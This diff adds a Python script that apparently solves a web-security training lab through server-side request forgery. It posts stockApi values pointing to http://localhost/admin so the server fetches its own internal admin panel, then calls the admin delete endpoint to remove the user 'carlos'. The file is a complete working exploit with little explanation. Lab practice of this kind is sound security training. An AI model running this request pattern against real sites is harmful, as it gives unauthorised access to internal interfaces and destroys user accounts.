@@ -1,0 +1,32 @@
+
+import requests
+session = requests.session()
+base_url = input("Enter the base URL:  ").strip().rstrip("/")
+stock_url = (f"{base_url}/product/stock")
+
+admin_payload = {
+    'stockApi': "http://localhost/admin"
+}
+
+try:
+    admin =session.post(stock_url, data=admin_payload, timeout=10)
+except requests.RequestException as e:
+    print(f"[*] Admin Request failed... {e}")
+    exit(1)
+
+if 'carlos' not in admin.text:
+    print(f"[*] Admin page not reached HTTP status: {admin.status_code}")
+    exit(1)
+print(f"[*] Reached Admin interface... HTTP status: {admin.status_code}")
+
+delete_payload = {
+    'stockApi': "http://localhost/admin/delete?username=carlos"
+}
+
+try:
+    delete_carlos = session.post(stock_url, data=delete_payload, timeout=10)
+except requests.RequestException as e:
+    print(f"[*] Deletion not completed: Error: {e}")
+    exit(1)
+print(f" Delete Request carried out:")
+print("Lab solved...")
